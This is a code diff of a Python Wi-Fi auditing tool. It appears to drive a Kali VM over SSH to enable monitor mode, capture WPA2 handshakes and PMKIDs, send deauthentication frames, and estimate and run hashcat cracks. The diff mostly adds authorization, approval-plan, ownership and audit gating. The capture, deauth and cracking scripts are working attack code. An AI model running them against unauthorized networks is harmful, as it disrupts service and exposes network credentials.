 def _guard_radio_script(script):
+    script = script.replace('command -v rfkill >/dev/null 2>&1 && { sudo -n rfkill unblock wifi >/dev/null 2>&1 || sudo -n rfkill unblock all >/dev/null 2>&1; }',
+                            'if [ -n "$RFKILL_ID" ]; then RADIO_CHANGED=1; sudo -n rfkill unblock "$RFKILL_ID" >/dev/null 2>&1; fi')
     script = script.replace('\nsudo -n airmon-ng stop "$MON" >/dev/null 2>&1\n', '\n')
     script = script.replace('mkdir -p "$(dirname "$OUT")"', _radio_guard_script() + '\nmkdir -p "$(dirname "$OUT")"', 1)
     script = script.replace('MON=$(iw dev | awk \'/Interface/{i=$2}/type monitor/{print i}\' | head -1)',
@@ -741,8 +1102,16 @@ def _capture_script(iface, bssid, channel, out, duration, deauth, client):
 set +e
 IFACE=@IFACE@; BSSID=@BSSID@; CH=@CH@; DUR=@DUR@; OUT=@OUT@; DEAUTH=@DEAUTH@; CLIENT=@CLIENT@
 mkdir -p "$(dirname "$OUT")"
+command -v rfkill >/dev/null 2>&1 && { sudo -n rfkill unblock wifi >/dev/null 2>&1 || sudo -n rfkill unblock all >/dev/null 2>&1; }
 sudo -n airmon-ng start "$IFACE" >/dev/null 2>&1
 MON=$(iw dev | awk '/Interface/{i=$2}/type monitor/{print i}' | head -1)
+if [ -z "$MON" ]; then
+  # Direct monitor mode fallback for drivers where airmon-ng fails (e.g. rtl8821cu, rtw88, mt7601u)
+  sudo -n ip link set dev "$IFACE" down >/dev/null 2>&1 || true
+  sudo -n iw dev "$IFACE" set type monitor >/dev/null 2>&1 || true
+  sudo -n ip link set dev "$IFACE" up >/dev/null 2>&1 || true
+  MON=$(iw dev | awk '/Interface/{i=$2}/type monitor/{print i}' | head -1)
+fi
 if [ -z "$MON" ]; then echo "MON=NONE"; exit 0; fi
 echo "MON=$MON"
 # Monitor-mode capture needs power save OFF, or the adapter sleeps between beacons and drops the
@@ -751,12 +1120,13 @@ sudo -n iw dev "$MON" set power_save off >/dev/null 2>&1 || iwconfig "$MON" powe
 echo "POWERSAVE=$(iw dev "$MON" get power_save 2>/dev/null | grep -oE 'on|off' | head -1)"
 # Always probe first: confirm the BSSID is really on air, and learn its channel + the ESSID it
 # actually broadcasts. A user-typed "Name:MAC" is NOT proof the MAC is that network's BSSID.
-timeout -k 3 12 sudo -n airodump-ng --bssid "$BSSID" --output-format csv -w "$OUT.scan" "$MON" >/dev/null 2>&1
+timeout -k 3 12 sudo -n airodump-ng --ignore-negative-one --bssid "$BSSID" --output-format csv -w "$OUT.scan" "$MON" >/dev/null 2>&1
+sudo -n chmod 644 "$OUT.scan"-*.csv 2>/dev/null || true
 ROW=$(awk -F, -v b="$BSSID" 'tolower($1) ~ tolower(b){print; exit}' "$OUT.scan-01.csv" 2>/dev/null)
 if [ -n "$ROW" ]; then
   echo "SEEN=yes"
   PROBE_CH=$(printf '%s' "$ROW" | awk -F, '{gsub(/ /,"",$4); print $4}')
-  echo "OBSERVED_ESSID=$(printf '%s' "$ROW" | awk -F, '{gsub(/^ +| +$/,"",$NF); print $NF}')"
+  echo "OBSERVED_ESSID=$(printf '%s' "$ROW" | awk -F, '{for (i=NF; i>=1; i--) { gsub(/^ +| +$/,"",$i); if ($i != "" && $i != "(not associated)") { print $i; exit } }}')"
   if [ -z "$CH" ] || [ "$CH" = "0" ]; then CH="$PROBE_CH"; fi
 else
   echo "SEEN=no"
@@ -774,8 +1144,11 @@ if [ "$DEAUTH" = "1" ]; then
   ( sleep 5; for i in 1 2 3 4; do sudo -n aireplay-ng --deauth 4 -a "$BSSID" ${CLIENT:+-c $CLIENT} "$MON" >/dev/null 2>&1; sleep 6; done ) &
   DJOB=$!
 fi
-timeout -k 5 "$DUR" sudo -n airodump-ng --bssid "$BSSID" $CHOPT --output-format pcap,csv -w "$OUT" "$MON" >/dev/null 2>&1
+timeout -k 5 "$DUR" sudo -n airodump-ng --ignore-negative-one --bssid "$BSSID" $CHOPT --output-format pcap,csv -w "$OUT" "$MON" >/dev/null 2>&1
+CAPTURE_RC=$?; echo "RC=$CAPTURE_RC"
+case "$CAPTURE_RC" in 0|124) ;; *) echo ERROR=capture_backend_failed;; esac
 [ -n "$DJOB" ] && kill "$DJOB" >/dev/null 2>&1
+sudo -n chmod 644 "$OUT"-01.* 2>/dev/null || true
 echo "CAPFILES:"; ls -1 "$OUT"-01.* 2>/dev/null
 HS=$(aircrack-ng "$OUT"-01.cap 2>/dev/null | grep -iE "handshake" | head -1)
 echo "HANDSHAKE=${HS:+yes}"
@@ -848,14 +1221,31 @@ def _scan_script(iface, out, duration):
 set +e
 IFACE=@IFACE@; OUT=@OUT@; DUR=@DUR@
 mkdir -p "$(dirname "$OUT")"
+command -v rfkill >/dev/null 2>&1 && { sudo -n rfkill unblock wifi >/dev/null 2>&1 || sudo -n rfkill unblock all >/dev/null 2>&1; }
 sudo -n airmon-ng start "$IFACE" >/dev/null 2>&1
 MON=$(iw dev | awk '/Interface/{i=$2}/type monitor/{print i}' | head -1)
+if [ -z "$MON" ]; then
+  # Direct monitor mode fallback for drivers where airmon-ng fails (e.g. rtl8821cu, rtw88, mt7601u)
+  sudo -n ip link set dev "$IFACE" down >/dev/null 2>&1 || true
+  sudo -n iw dev "$IFACE" set type monitor >/dev/null 2>&1 || true
+  sudo -n ip link set dev "$IFACE" up >/dev/null 2>&1 || true
+  MON=$(iw dev | awk '/Interface/{i=$2}/type monitor/{print i}' | head -1)
+fi
 if [ -z "$MON" ]; then echo "MON=NONE"; exit 0; fi
 echo "MON=$MON"
-timeout -k 5 "$DUR" sudo -n airodump-ng --output-format csv -w "$OUT" "$MON" >/dev/null 2>&1
+# Power save must be off, otherwise the adapter sleeps between beacons and misses APs during channel hopping
+sudo -n iw dev "$MON" set power_save off >/dev/null 2>&1 || iwconfig "$MON" power off >/dev/null 2>&1
+BAND_OPT=""
+if iw phy "${PHY:-phy0}" info 2>/dev/null | grep -E -q "Band 2:|5[0-9]{3} MHz"; then
+  BAND_OPT="--band abg"
+fi
+timeout -k 5 "$DUR" sudo -n airodump-ng --output-format csv --write-interval 1 --ignore-negative-one $BAND_OPT -w "$OUT" "$MON" >/dev/null 2>&1
+SCAN_RC=$?; echo "SCAN_RC=$SCAN_RC"
+case "$SCAN_RC" in 0|124) ;; *) echo ERROR=monitor_scan_failed; exit 1;; esac
 sudo -n airmon-ng stop "$MON" >/dev/null 2>&1
+sudo -n chmod 644 "$OUT-01.csv" 2>/dev/null || true
 echo "CSV_BEGIN"
-cat "$OUT-01.csv" 2>/dev/null
+sudo -n cat "$OUT-01.csv" 2>/dev/null || cat "$OUT-01.csv" 2>/dev/null
 echo "CSV_END"
 echo "DONE"
 '''
@@ -866,35 +1256,18 @@ echo "DONE"
 
 
 def _parse_ap_csv(text):
-    """Parse airodump-ng's CSV AP section into [{bssid, channel, essid, power, privacy}]. Columns
-    are read by the header row, not fixed offsets, so it survives airodump layout changes — nothing
-    hard-coded. power (dBm, nearer 0 = stronger) and privacy let callers rank/show the list."""
-    aps, header = [], None
-    for raw in text.splitlines():
-        line = raw.strip()
-        if not line:
-            continue
-        if line.startswith("Station MAC"):   # the client section begins; APs are done
-            break
-        cols = [c.strip() for c in raw.split(",")]
-        if line.startswith("BSSID"):          # header row -> map column name to index
-            header = {name.lower(): i for i, name in enumerate(cols)}
-            continue
-        if header is None or not _is_bssid(cols[0]):
-            continue
-        def col(name, default=""):
-            i = header.get(name)
-            return cols[i] if i is not None and i < len(cols) else default
-        aps.append({"bssid": cols[0].lower(), "channel": col("channel"), "essid": col("essid"),
-                    "power": col("power"), "privacy": col("privacy")})
-    return aps
+    try:
+        rows = _scan.parse_csv(text)
+    except ValueError:
+        return []
+    return [{**row, 'bssid': (row['bssid'] or '').lower()} for row in rows if _is_bssid(row['bssid'] or '')]
 
 
 def _power_val(ap):
     """airodump Power as an int for sorting (nearer 0 = stronger); unknown/invalid sinks to the end."""
     try:
         p = int(ap.get("power") or -999)
-        return p if p != 0 else -999   # 0 means 'never got a signal reading'
+        return p if p not in (0, -1) else -999   # 0 means 'never got a signal reading'
     except (TypeError, ValueError):
         return -999
 
@@ -905,10 +1278,16 @@ def _scan_aps(ctx, iface, duration=20):
     out = f"{_WIFI_CAP_DIR}/scan-{uuid.uuid4().hex[:8]}"
     proc = _ssh_exec(ctx, _guard_radio_script(_scan_script(iface, out, duration)), duration + 60)
     sout = proc.stdout or ""
-    if "MON=NONE" in sout or re.search(r'^ERROR=', sout, re.M):
+    if proc.returncode or "CSV_BEGIN" not in sout or "CSV_END" not in sout or "MON=NONE" in sout or re.search(r'^ERROR=', sout, re.M):
         return None, sout
     csv = sout.split("CSV_BEGIN", 1)[-1].split("CSV_END", 1)[0] if "CSV_BEGIN" in sout else ""
-    return _parse_ap_csv(csv), sout
+    try:
+        rows = _scan.parse_csv(csv)
+    except ValueError:
+        return None, sout
+    if 'CLEANUP=failed' in sout:
+        return None, sout
+    return [{**row, 'bssid': (row['bssid'] or '').lower()} for row in rows if _is_bssid(row['bssid'] or '')], sout
 
 
 def _resolve_essid(ctx, essid, iface, duration=20):
@@ -941,13 +1320,10 @@ def _cap_meta_path(run_id):
 
 def _cap_meta_save(run_id, meta):
     p = _cap_meta_path(run_id)
-    if not p:
-        return
-    try:
-        p.parent.mkdir(parents=True, exist_ok=True)
-        p.write_text(json.dumps(meta))
-    except Exception:
-        pass
+    if not p or p.parent.is_symlink():
+        raise ValueError('Invalid capture metadata destination')
+    with _state.locked(p):
+        _state.write(p, meta)
 
 
 def _cap_meta_load(run_id):
@@ -970,8 +1346,76 @@ def _cap_launch_script(out, script):
             f"cat > {jq}.sh <<'AUNDA_CAP_EOF'\n{body}\nAUNDA_CAP_EOF\n"
             f"if command -v setsid >/dev/null 2>&1; then setsid nohup bash {jq}.sh > {jq}.stdout 2>&1 &\n"
             f"else nohup bash {jq}.sh > {jq}.stdout 2>&1 & fi\n"
-            f"echo $! > {jq}.pgid\n"
+            f'PID=$!; echo "$PID" > {jq}.pgid\n'
+            f'ps -p "$PID" -o lstart= > {jq}.identity\n'
             "echo STARTED\n")
+
+
+
+def _owned_cancel_script(path, capture=False):
+    driver = path + '.sh' if capture else path + '/driver.sh'
+    pidfile = path + '.pgid' if capture else path + '/pgid'
+    identity = path + '.identity' if capture else path + '/identity'
+    return (f'# WIFI_OWNED_CANCEL\nPG=$(cat {shlex.quote(pidfile)} 2>/dev/null)\n'
+            'case "$PG" in ""|*[!0-9]*) echo OWNED=no; exit 1;; esac\n'
+            '[ "$PG" -gt 1 ] || { echo OWNED=no; exit 1; }\n'
+            f'EXPECTED=$(cat {shlex.quote(identity)} 2>/dev/null)\n'
+            'ACTUAL=$(ps -p "$PG" -o lstart= 2>/dev/null)\n'
+            '[ -n "$EXPECTED" ] && [ "$EXPECTED" = "$ACTUAL" ] || { echo OWNED=no; exit 1; }\n'
+            f'DRIVER={shlex.quote(driver)}\nCOMMAND=$(ps -p "$PG" -o args= 2>/dev/null)\n'
+            'if [ "$COMMAND" != "bash $DRIVER" ] && [ "$COMMAND" != "/bin/bash $DRIVER" ] && '
+            '[ "$COMMAND" != "/usr/bin/bash $DRIVER" ]; then echo OWNED=no; exit 1; fi\n'
+            'echo OWNED=yes\n'
+            'GROUP=$(ps -p "$PG" -o pgid= | tr -d " ")\n'
+            'if [ "$GROUP" = "$PG" ]; then kill -TERM -- -"$PG" 2>/dev/null; '
+            'else pkill -TERM -P "$PG" 2>/dev/null; kill -TERM "$PG" 2>/dev/null; fi\n')
+
+
+def _observe_owned_job(ctx, row, session_id, cancel=False):
+    if row.get('session') != session_id:
+        return {'state': 'unknown', 'error': 'Job belongs to another session', 'cleanup': 'unknown'}
+    run_id, kind = row['run_id'], row['tool']
+    backend = 'vm' if row.get('backend') == 'parallels' else row.get('backend', 'mac')
+    capture = kind == 'wifi_capture'
+    path = f'{_WIFI_CAP_DIR}/{run_id}' if capture else _crack_jobdir(run_id, backend)
+    if cancel:
+        proc = _crack_exec(ctx, 'vm' if capture else backend, _owned_cancel_script(path, capture), 30)
+        if proc.returncode or 'OWNED=yes' not in (proc.stdout or ''):
+            return {'run_id': run_id, 'state': 'unknown', 'cleanup': 'unknown', 'error': 'Process ownership/identity not verified; no cancellation confirmed'}
+        _audit(ctx, {'event': kind, 'status': 'cancel_requested', 'run_id': run_id, 'session_id': session_id})
+        saved = _state.directory('jobs') / (run_id + '.json')
+        with _state.locked(saved):
+            current = _state.read(saved) or row
+            current['cancel_requested'] = time.time()
+            _state.write(saved, current)
+            row = current
+    if capture:
+        stdout, alive, done = _cap_read(ctx, path)
+        diag = dict(line.split('=', 1) for line in stdout.splitlines() if '=' in line)
+        cleanup = diag.get('CLEANUP', 'unknown')
+        state = ('cancel_requested' if cancel else 'capturing') if alive else (
+            'unknown' if '__CAP_DONE__' not in stdout else 'failed' if diag.get('ERROR') else
+            'canceled' if diag.get('STOPPED') == 'yes' else 'finished')
+        return {'run_id': run_id, 'state': state, 'alive': alive, 'cleanup': cleanup}
+    # Unified progress reads job metadata only, never runs hashcat --show.
+    jq = shlex.quote(path)
+    script = (f'# WIFI_PROGRESS_READ\nJOB={jq}\n'
+              'echo "STATE=$(cat "$JOB/state" 2>/dev/null)"\n'
+              'echo "PHASE=$(cat "$JOB/phase" 2>/dev/null)"\n'
+              'PG=$(cat "$JOB/pgid" 2>/dev/null)\n'
+              'case "$PG" in ""|*[!0-9]*) echo ALIVE=unknown;; *) '
+              'if [ "$PG" -gt 1 ] && kill -0 "$PG" 2>/dev/null; then echo ALIVE=yes; else echo ALIVE=no; fi;; esac\n')
+    proc = _crack_exec(ctx, backend, script, 30)
+    fields = dict(line.split('=', 1) for line in (proc.stdout or '').splitlines()
+                  if '=' in line and line.split('=', 1)[0] in ('STATE', 'PHASE', 'ALIVE')) if proc.returncode == 0 else {}
+    alive = fields.get('ALIVE')
+    if alive not in ('yes', 'no'):
+        return {'run_id': run_id, 'state': 'unknown', 'cleanup': 'unknown'}
+    state = fields.get('STATE') or 'unknown'
+    if cancel or row.get('cancel_requested'):
+        state = 'cancel_requested' if alive == 'yes' else (state if state in ('done', 'cracked', 'budget_exhausted', 'NOHASH', 'failed') else 'canceled')
+    return {'run_id': run_id, 'state': state, 'alive': alive == 'yes',
+            'phase': fields.get('PHASE'), 'cleanup': 'not_applicable' if alive == 'no' else 'pending'}
 
 
 def _cap_read(ctx, out, timeout=30):
@@ -980,10 +1424,13 @@ def _cap_read(ctx, out, timeout=30):
     s = (f'echo __O_BEGIN__\ncat {jq}.stdout 2>/dev/null\necho __O_END__\n'
          f'PG=$(cat {jq}.pgid 2>/dev/null)\n'
          f'if [ -n "$PG" ] && kill -0 "$PG" 2>/dev/null; then echo ALIVE=yes; else echo ALIVE=no; fi\n')
-    o = (_ssh_exec(ctx, s, timeout).stdout or "")
+    proc = _ssh_exec(ctx, s, timeout)
+    o = proc.stdout or ''
+    if proc.returncode or not re.search(r'^ALIVE=(yes|no)$', o, re.M):
+        raise ValueError('Capture status unavailable; process/cleanup unknown')
     stdout = o.split("__O_BEGIN__", 1)[-1].split("__O_END__", 1)[0] if "__O_BEGIN__" in o else ""
     alive = "ALIVE=yes" in o
-    done = ("__CAP_DONE__" in stdout) or not alive
+    done = not alive  # A marker alone cannot prove the driver has exited.
     return stdout.strip("\n"), alive, done
 
 
@@ -1020,7 +1467,8 @@ def _capture_finish(ctx, run_id, session_id, out, sout, meta):
             record.update(error=diagnostics["ERROR"], state="failed", hash22000_ready=False,
                           pmkid_captured=False, capture_22000=None)
         elif diagnostics.get("RC") not in (None, "0", "124", "130"):
-            record.update(error="pmkid_backend_failed", state="failed")
+            record.update(error="pmkid_backend_failed", state="failed", hash22000_ready=False,
+                          pmkid_captured=False, capture_22000=None)
         if record["cleanup"] == "failed":
             record["cleanup_warning"] = "Adapter restoration failed; inspect it before another radio job."
         if not hash_ok:
@@ -1030,7 +1478,7 @@ def _capture_finish(ctx, run_id, session_id, out, sout, meta):
                                  "fall back to deauth or use the WPA2 route for SAE-only/Enterprise.")
         _save_artifact(ctx, session_id, record)
         _audit(ctx, {"ts": record["ts"], "run_id": run_id, "session_id": session_id, "event": "wifi_capture",
-                     "bssid": bssid, "approval": mode, "method": "pmkid", "hash22000_ready": hash_ok})
+                     "bssid": bssid, "approval": mode, "method": "pmkid", "hash22000_ready": record["hash22000_ready"]})
         return json.dumps(record, ensure_ascii=False)
 
     parsed = dict(line.split("=", 1) for line in sout.splitlines() if "=" in line and line.split("=", 1)[0]
@@ -1051,15 +1499,18 @@ def _capture_finish(ctx, run_id, session_id, out, sout, meta):
               "capture_cap": f"{out}-01.cap", "capture_22000": f"{out}.22000" if hash_ok else None,
               "ts": time.time(), "raw_tail": sout.strip()[-400:]}
     record.update(cleanup=diagnostics.get("CLEANUP", "unknown"),
+                  returncode=diagnostics.get("RC"),
                   state=("interrupted" if "__CAP_DONE__" not in sout else
                          "canceled" if diagnostics.get("STOPPED") == "yes" else "finished"))
     if diagnostics.get("ERROR"):
-        record.update(error=diagnostics["ERROR"], state="failed")
+        record.update(error=diagnostics["ERROR"], state="failed", hash22000_ready=False,
+                      capture_22000=None)
+    elif diagnostics.get("RC") not in (None, "0", "124", "130") or re.search(
+            r'\b(?:Aborted|Segmentation fault|core dumped)\b', sout, re.I):
+        record.update(error="capture_backend_failed", state="failed", hash22000_ready=False,
+                      capture_22000=None)
     if record["cleanup"] == "failed":
         record["cleanup_warning"] = "Adapter restoration failed; inspect it before another radio job."
-    _save_artifact(ctx, session_id, record)
-    _audit(ctx, {k: record[k] for k in ("ts", "run_id", "session_id", "event", "bssid", "approval",
-                                        "handshake_captured", "hash22000_ready")})
     if parsed.get("MON") == "NONE":
         record["error"] = "monitor mode could not be enabled (adapter passed through to the VM? driver loaded?)"
     elif seen == "no":
@@ -1083,14 +1534,17 @@ def _capture_finish(ctx, run_id, session_id, out, sout, meta):
                            "injection-capable adapter/driver (e.g. the morrownr/8821cu DKMS driver, or an "
                            "Alfa AWUS036ACH / mt7612u), or try a clientless PMKID capture instead.")
     elif not handshake and seen == "yes":
-        record["warning"] = ("On air but no handshake captured. If a client is connected, pass its MAC as "
-                             "`client` and enable deauth; if NO client is associated, deauth cannot help — "
-                             "use method='pmkid' (clientless) instead.")
+        record["warning"] = ("On air but no handshake captured. For confirmed WPA2-PSK, prefer a normal "
+                             "reconnect by an owner-controlled test client. PMKID is conditional and active; "
+                             "a new attempt needs approval. Do not automatically escalate to deauth.")
         if power_save == "on":
             record["warning"] += " Note: power_save is still ON (could not disable it) — frames may be dropped."
     elif observed_essid and essid and observed_essid.lower() != essid.lower():
         record["warning"] = (f"BSSID {bssid} is on air but broadcasts ESSID '{observed_essid}', not the "
                              f"'{essid}' you named — confirm this is the intended network before cracking.")
+    _save_artifact(ctx, session_id, record)
+    _audit(ctx, {k: record[k] for k in ("ts", "run_id", "session_id", "event", "bssid", "approval",
+                                        "handshake_captured", "hash22000_ready")})
     return json.dumps(record, ensure_ascii=False)
 
 
@@ -1098,8 +1552,35 @@ def wifi_capture(ctx, args, session_id="", **kwargs):
     """Capture a WPA handshake / PMKID from an AUTHORIZED AP, DETACHED in the VM (so it never stalls
     the gateway). action='start' launches + briefly polls; 'status' polls; 'cancel' stops."""
     action = (args.get("action") or "start").strip().lower()
+    if action == 'plan':
+        try:
+            bssid = _hints.target(args.get('bssid'))
+            ok, why = _wifi_authorized(bssid, args.get('essid', ''))
+            if not ok:
+                raise ValueError(why)
+            recommendation = _assess.recommend(args.get('security', 'unknown'))
+            method = args.get('method') or recommendation['method']
+            if not method or method not in ('handshake', 'pmkid'):
+                raise ValueError('Classify WPA2-PSK security with the owner before a capture plan')
+            if args.get('security', 'unknown') != 'wpa2_psk':
+                raise ValueError('Capture route requires confirmed WPA2-PSK; unknown/mixed/SAE/Enterprise need classification')
+            duration = int(args.get('duration', 90))
+            if not 15 <= duration <= 600:
+                raise ValueError('Capture duration must be 15..600 seconds')
+            stage = args.get('stage_backend')
+            if stage not in (None, 'mac'):
+                raise ValueError('stage_backend must be mac or omitted')
+            start = {k: args[k] for k in ('essid', 'channel', 'deauth', 'client', 'stage_backend') if k in args}
+            start.update(action='start', bssid=bssid, method=method, duration=duration, initial_wait=0,
+                         plan_id=uuid.uuid4().hex[:12])
+            if len(_capture_plans) >= 128:
+                _capture_plans.pop(next(iter(_capture_plans)))
+            _capture_plans[start['plan_id']] = (session_id, time.monotonic(), start)
+            return json.dumps({**_action_plan('capture', start, json.dumps(start)), 'recommendation': recommendation})
+        except (ValueError, TypeError) as exc:
+            return json.dumps({'error': str(exc)})
     if action not in ("start", "status", "cancel"):
-        action = "start"
+        return json.dumps({'error': 'Unknown capture action'})
 
     # ---- poll / stop a running detached capture ----
     if action in ("status", "cancel"):
@@ -1110,24 +1591,12 @@ def wifi_capture(ctx, args, session_id="", **kwargs):
         ok_vm, detail = _vm_reachable(ctx)
         if not ok_vm:
             return json.dumps({"error": f"Kali VM unreachable — {detail}", "run_id": run_id})
-        if action == "cancel":
-            stdout, alive, done = _cap_read(ctx, out)
-            if done:
-                return _capture_finish(ctx, run_id, session_id, out, stdout, _cap_meta_load(run_id) or {})
-            jq = shlex.quote(out)
-            _ssh_exec(ctx, (f'PG=$(cat {jq}.pgid 2>/dev/null)\n'
-                            'case "$PG" in ""|*[!0-9]*) exit 1;; esac\n'
-                            '[ "$PG" -gt 1 ] || exit 1\n'
-                            f'ps -p "$PG" -o args= | grep -F -- {shlex.quote(out + ".sh")} >/dev/null || exit 1\n'
-                            'sudo -n kill -TERM -- -"$PG" 2>/dev/null || kill -TERM -"$PG" 2>/dev/null\n'
-                            'pkill -TERM -P "$PG" 2>/dev/null; kill -TERM "$PG" 2>/dev/null\n'), 30)
-            _audit(ctx, {"ts": time.time(), "run_id": run_id, "session_id": session_id,
-                         "event": "wifi_capture", "status": "cancel_requested"})
-            stdout, alive, done = _cap_read(ctx, out)
-            if done:
-                return _capture_finish(ctx, run_id, session_id, out, stdout, _cap_meta_load(run_id) or {})
-            return json.dumps({"run_id": run_id, "state": "cancel_requested", "alive": alive,
-                               "message": "Stop requested; poll status to verify process exit and adapter cleanup."})
+        meta = _cap_meta_load(run_id) or {}
+        if meta.get('session_id') != session_id:
+            return json.dumps({'error': 'Capture ownership not verified', 'state': 'unknown', 'cleanup': 'unknown'})
+        if action == 'cancel':
+            return json.dumps(_observe_owned_job(ctx, {'tool': 'wifi_capture', 'run_id': run_id,
+                'backend': 'vm', 'session': session_id}, session_id, cancel=True))
         stdout, alive, done = _cap_read(ctx, out)
         if not done:
             return json.dumps({"run_id": run_id, "state": "capturing", "alive": alive,
@@ -1137,6 +1606,12 @@ def wifi_capture(ctx, args, session_id="", **kwargs):
 
     # ---- start a new capture ----
     run_id = uuid.uuid4().hex[:12]
+    clean = {k: v for k, v in args.items() if k != '_approval_ticket'}
+    plan = _capture_plans.pop(args.get('plan_id'), None)
+    if (not plan or plan[0] != session_id or time.monotonic() - plan[1] > 120 or plan[2] != clean
+            or not _scan.action_consume(args.get('_approval_ticket'), session_id, 'wifi_capture', clean)):
+        _audit(ctx, {'event': 'wifi_capture_blocked', 'session_id': session_id, 'run_id': run_id})
+        return json.dumps({'error': 'Create and confirm the exact capture plan before start', 'run_id': run_id})
     try:
         bssid = (args.get("bssid") or "").strip()
         essid = (args.get("essid") or "").strip()
@@ -1193,24 +1668,9 @@ def wifi_capture(ctx, args, session_id="", **kwargs):
                 f"channel={channel or 'auto'} duration={duration}s deauth={'ON' if deauth else 'off'}"
                 f"{' client=' + client if client else ''}. {why}")
         synth_cmd = f"wifi_capture {bssid} method={method} dur={duration} deauth={deauth}"
-        # deauth is disruptive, so it stays gated by a FRESH human approval — but only once per
-        # (session, BSSID) while the auto-approve window is open, not on every capture of the same
-        # authorized AP. A new target, or a new/expired session, prompts again.
-        if deauth:
-            dkey = (session_id, bssid.lower())
-            if dkey in _deauth_approved and _autoapprove_left() != 0:
-                mode = "auto"
-            elif ask_once(synth_cmd, desc, rule_key=f"wifi_deauth:{uuid.uuid4().hex}"):
-                mode = "manual"
-                _deauth_approved.add(dkey)
-            else:
-                mode = None
-        elif _autoapprove_left() != 0:
-            mode = "auto"
-        elif _autoapprove_default(ctx) and _unlock_autoapprove(ctx, session_id):
-            mode = "auto"
-        else:
-            mode = "manual" if ask_once(synth_cmd, desc, rule_key="wifi_capture") else None
+        mode = 'native_exact_plan'
+        if deauth and not ask_once(synth_cmd, desc, rule_key=f'wifi_deauth:{uuid.uuid4().hex}'):
+            mode = None
         if not mode:
             _audit(ctx, {"ts": time.time(), "run_id": run_id, "session": session_id, "event": "wifi_capture",
                          "bssid": bssid, "mode": "denied"})
@@ -1227,8 +1687,10 @@ def wifi_capture(ctx, args, session_id="", **kwargs):
                   else _capture_script(iface, bssid, chan, out, duration, deauth, client))
         script = _guard_radio_script(script)
         meta = {"bssid": bssid, "essid": essid, "deauth": deauth, "method": method,
-                "chan": chan, "iface": iface, "mode": mode}
+                "chan": chan, "iface": iface, "mode": mode, "session_id": session_id,
+                "stage_backend": args.get("stage_backend")}
         _cap_meta_save(run_id, meta)
+        _progress.record(globals(), ctx, args, session_id, {'run_id': run_id, 'event': 'wifi_capture', 'backend': 'vm', 'state': 'launching'})
         proc = _ssh_exec(ctx, _cap_launch_script(out, script), 45)
         if "STARTED" not in (proc.stdout or ""):
             return json.dumps({"error": "could not launch the capture in the VM.", "run_id": run_id,
@@ -1429,7 +1891,8 @@ exit 0
               f"cd {jq}\n"
               f"if command -v setsid >/dev/null 2>&1; then setsid nohup bash {jq}/driver.sh </dev/null >/dev/null 2>&1 &\n"
               f"else nohup bash {jq}/driver.sh </dev/null >/dev/null 2>&1 & fi\n"
-              f"echo $! > {jq}/pgid\n"
+              f'PID=$!; echo "$PID" > {jq}/pgid\n'
+              f'ps -p "$PID" -o lstart= > {jq}/identity\n'
               "echo STARTED\n")
     return launch
 
@@ -1607,28 +2070,21 @@ def _phase_keyspace(name, wl_lines, rule_count, seed_count):
     return None
 
 
-_SPEED_RE = re.compile(r"Speed\.[#\d.]*:\s*([\d.]+)\s*([kMGT]?)H/s", re.I)
-_SPEED_MUL = {"": 1, "k": 1e3, "m": 1e6, "g": 1e9, "t": 1e12}
-
-
 def _parse_hashrate(text):
-    """Sum the per-device 'Speed...: N kH/s' lines from `hashcat -b -m 22000` into H/s."""
-    total = 0.0
-    for num, unit in _SPEED_RE.findall(text or ""):
-        total += float(num) * _SPEED_MUL.get(unit.lower(), 1)
-    return total or None
+    """Use the aggregate speed once, or sum unique per-device measurements."""
+    return _bench.parse_speed(text)
 
 
 def _crack_methods(ctx, backend, hashcat_bin, hc_opts, wordlist, rule, essid, digit_lengths, order):
     """Benchmark the backend's WPA2 hashrate, then return each candidate method with its keyspace and
     a predicted ETA = keyspace / rate (the model predicts time from benchmark ÷ keyspace)."""
-    wl_q, rule_q, hc_q = _vm_token(wordlist), _vm_token(rule), shlex.quote(hashcat_bin)
-    script = (f'echo BENCH:; {hc_q} -b -m 22000 --quiet {hc_opts} 2>/dev/null | grep -iE "^Speed"; echo ENDBENCH\n'
-              f'echo "WLN=$(wc -l < {wl_q} 2>/dev/null | tr -d \' \')"\n'
+    wl_q, rule_q = _vm_token(wordlist), _vm_token(rule)
+    measured_rate = _backend_hashrate(ctx, backend, hashcat_bin, hc_opts)
+    script = (f'echo "WLN=$(wc -l < {wl_q} 2>/dev/null | tr -d \' \')"\n'
               f'echo "RULEN=$(wc -l < {rule_q} 2>/dev/null | tr -d \' \')"\n')
-    proc = _crack_exec(ctx, backend, script, 240)
-    out = proc.stdout or ""
-    rate = _parse_hashrate(out)
+    proc = _crack_exec(ctx, backend, script, 30)
+    out = (proc.stdout or "") if proc.returncode == 0 else ""
+    rate = measured_rate
     def _int(tag):
         m = re.search(rf"{tag}=(\d+)", out)
         return int(m.group(1)) if m else 0
@@ -1671,11 +2127,43 @@ def _mask_escape(s):
     return (s or "").replace("?", "??")   # a literal '?' in a hashcat mask is '??'
 
 
-def _backend_hashrate(ctx, backend, hashcat_bin, hc_opts, timeout=240):
-    """WPA2 hashrate (H/s) of the backend via `hashcat -b -m 22000`, or None if unavailable."""
+def _benchmark_identity(ctx, backend, hashcat_bin, hc_opts):
     hc = shlex.quote(hashcat_bin)
-    proc = _crack_exec(ctx, backend, f'{hc} -b -m 22000 --quiet {hc_opts} 2>/dev/null | grep -iE "^Speed"', timeout)
-    return _parse_hashrate(proc.stdout or "")
+    # All identity probes run on the selected backend, using its actual binary/options.
+    probe = _crack_exec(ctx, backend,
+        f'echo WIFI_BENCH_ID; command -v {hc} || exit 1; {hc} --version || exit 1; '
+        f'echo DEVICES; {hc} -I {hc_opts}', 30)
+    if probe.returncode or not (probe.stdout or '').startswith('WIFI_BENCH_ID\n'):
+        return None
+    lines = probe.stdout.splitlines()
+    if len(lines) < 5 or 'DEVICES' not in lines:
+        return None
+    marker = lines.index('DEVICES')
+    devices = '\n'.join(lines[marker + 1:]).strip()
+    if not devices or not re.search(r'(Device|Processor|Metal|OpenCL|CUDA)', devices, re.I):
+        return None
+    return {'backend': backend, 'instance': _ssh_target(ctx) if backend == 'vm' else os.uname().nodename,
+                'binary': lines[1], 'version': lines[2], 'devices': devices,
+                'options': hc_opts, 'benchmark_options': ['-b', '-m', '22000', '--runtime=120', '--quiet'], 'mode': 22000}
+
+
+def _backend_hashrate(ctx, backend, hashcat_bin, hc_opts, timeout=240):
+    """Measured-only cached speed for the selected backend; no backend fallback."""
+    _benchmark_record.set(None)
+    identity = _benchmark_identity(ctx, backend, hashcat_bin, hc_opts)
+    if not identity:
+        return None
+    cached = _bench.get(_state, identity)
+    if cached:
+        _benchmark_record.set({**cached, 'cache_hit': True})
